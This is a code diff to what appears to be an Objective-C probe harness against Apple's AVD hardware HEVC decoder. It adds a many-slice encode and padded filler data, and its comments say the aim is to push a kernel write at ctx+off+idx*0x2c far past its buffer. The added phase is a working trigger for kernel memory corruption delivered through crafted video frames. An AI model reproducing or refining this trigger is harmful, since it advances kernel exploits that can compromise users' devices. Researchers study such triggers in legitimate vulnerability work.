@@ -50,11 +50,12 @@ static void AVDDecCallback(void *refcon, void *sf, OSStatus status,
 }
 
 // Encode one HEVC frame. Returns a +1 sample buffer or NULL.
-static CMSampleBufferRef AVDEncodeHEVC(int w, int h, int q) {
+static CMSampleBufferRef AVDEncodeHEVC(int w, int h, int q, int slices) {
     VTCompressionSessionRef enc = NULL;
     OSStatus st = VTCompressionSessionCreate(kCFAllocatorDefault, w, h,
         kCMVideoCodecType_HEVC, NULL, NULL, NULL, AVDEncCallback, NULL, &enc);
-    [[ProbeLog shared] log:@"AVD enc: create %dx%d q=%d st=%d enc=%p", w, h, q, (int)st, enc];
+    [[ProbeLog shared] log:@"AVD enc: create %dx%d q=%d slices=%d st=%d enc=%p",
+        w, h, q, slices, (int)st, enc];
     if (st != noErr || !enc) return NULL;
 
     NSDictionary *props = @{
@@ -66,7 +67,14 @@ static CMSampleBufferRef AVDEncodeHEVC(int w, int h, int q) {
     VTSessionSetProperties((VTSessionRef)enc, (__bridge CFDictionaryRef)props);
     if (q > 0) {
         VTSessionSetProperty((VTSessionRef)enc,
-            (__bridge NSString *)kVTCompressionPropertyKey_Quality, (__bridge CFNumberRef)@(q));
+            kVTCompressionPropertyKey_Quality, (__bridge CFNumberRef)@(q));
+    }
+    if (slices > 0) {
+        // Private AVE property used by the existing encode matrix; the decoder
+        // command then carries this many slice entries.
+        OSStatus ps = VTSessionSetProperty((VTSessionRef)enc,
+            CFSTR("NumberOfSlices"), (__bridge CFNumberRef)@(slices));
+        [[ProbeLog shared] log:@"AVD enc: NumberOfSlices=%d st=%d", slices, (int)ps];
     }
 
     CVPixelBufferRef pb = NULL;
@@ -100,7 +108,7 @@ static CMSampleBufferRef AVDEncodeHEVC(int w, int h, int q) {
         NULL, NULL, &eflags);
     [[ProbeLog shared] log:@"AVD enc: encode st=%d flags=%u", (int)st, (unsigned)eflags];
     if (st == noErr) {
-        dispatch_semaphore_wait(gEncSem, dispatch_time(DISPATCH_TIME_NOW, 5 * NSEC_PER_SEC));
+        dispatch_semaphore_wait(gEncSem, dispatch_time(DISPATCH_TIME_NOW, 8 * NSEC_PER_SEC));
     }
     VTCompressionSessionCompleteFrames(enc, kCMTimeInvalid);
     CVPixelBufferRelease(pb);
@@ -231,7 +239,7 @@ static BOOL AVDDecodeOne(CMSampleBufferRef sb, CMVideoFormatDescriptionRef fmt,
     gDecSem = dispatch_semaphore_create(0);
     gDecCount = 0;
     VTDecodeInfoFlags iflags = 0;
-    st = VTDecompressionSessionDecodeFrame(dec, sb, 0, NULL, &iflags, NULL);
+    st = VTDecompressionSessionDecodeFrame(dec, sb, 0, NULL, &iflags);
     [[ProbeLog shared] log:@"AVD %s: decode st=%d iflags=%u", label, (int)st, (unsigned)iflags];
     if (st == noErr) {
         dispatch_semaphore_wait(gDecSem, dispatch_time(DISPATCH_TIME_NOW, 5 * NSEC_PER_SEC));
@@ -274,7 +282,7 @@ static NSData *AVDInsertFiller(NSData *sample, NSUInteger padLen, BOOL *annexBOu
 void ProbeAVD_Decode(void) {
     [[ProbeLog shared] log:@"AVD: HEVC decode reachability + slice-offset sweep"];
 
-    CMSampleBufferRef enc = AVDEncodeHEVC(640, 480, 0);
+    CMSampleBufferRef enc = AVDEncodeHEVC(640, 480, 0, 0);
     if (!enc) {
         [[ProbeLog shared] log:@"AVD: encode failed, abort"];
         return;
@@ -328,6 +336,41 @@ void ProbeAVD_Decode(void) {
         }
         AVDDecodeOne(sb, fmt, "pad");
         CFRelease(sb);
+    }
+
+    // Multi-slice phase: a large frame encoded with many slices, so the
+    // kernel loop count at ctx+0x1c is large. Combined with a padded first
+    // slice offset this walks the ctx+off+idx*0x2c write far past the window.
+    CMSampleBufferRef enc2 = AVDEncodeHEVC(1920, 1080, 0, 64);
+    if (enc2) {
+        CMVideoFormatDescriptionRef fmt2 =
+            (CMVideoFormatDescriptionRef)CFRetain(CMSampleBufferGetFormatDescription(enc2));
+        NSData *sample2 = AVDSampleData(enc2);
+        CFRelease(enc2);
+        if (fmt2 && sample2) {
+            BOOL ab2 = NO;
+            NSArray<NSData *> *nals2 = AVDSplitNALs(sample2, &ab2);
+            [[ProbeLog shared] log:@"AVD slice: len=%lu annexB=%d nals=%lu",
+                (unsigned long)sample2.length, (int)ab2, (unsigned long)nals2.count];
+            CMSampleBufferRef sb2 = AVDSampleWithData(sample2, fmt2, CMTimeMake(0, 30));
+            if (sb2) { AVDDecodeOne(sb2, fmt2, "slice-base"); CFRelease(sb2); }
+            const NSUInteger pads2[] = { 0x30000, 0x40000 };
+            for (size_t i = 0; i < sizeof(pads2) / sizeof(pads2[0]); i++) {
+                BOOL ab = NO;
+                NSData *mod = AVDInsertFiller(sample2, pads2[i], &ab);
+                if (!mod) {
+                    [[ProbeLog shared] log:@"AVD slice pad[%zu]: insert failed", i];
+                    continue;
+                }
+                [[ProbeLog shared] log:@"AVD slice pad[%zu]=0x%lx: len=%lu",
+                    i, (unsigned long)pads2[i], (unsigned long)mod.length];
+                CMSampleBufferRef sb = AVDSampleWithData(mod, fmt2, CMTimeMake(0, 30));
+                if (sb) { AVDDecodeOne(sb, fmt2, "slice-pad"); CFRelease(sb); }
+            }
+        }
+        if (fmt2) CFRelease(fmt2);
+    } else {
+        [[ProbeLog shared] log:@"AVD slice: multi-slice encode failed"];
     }
 
     CFRelease(fmt);
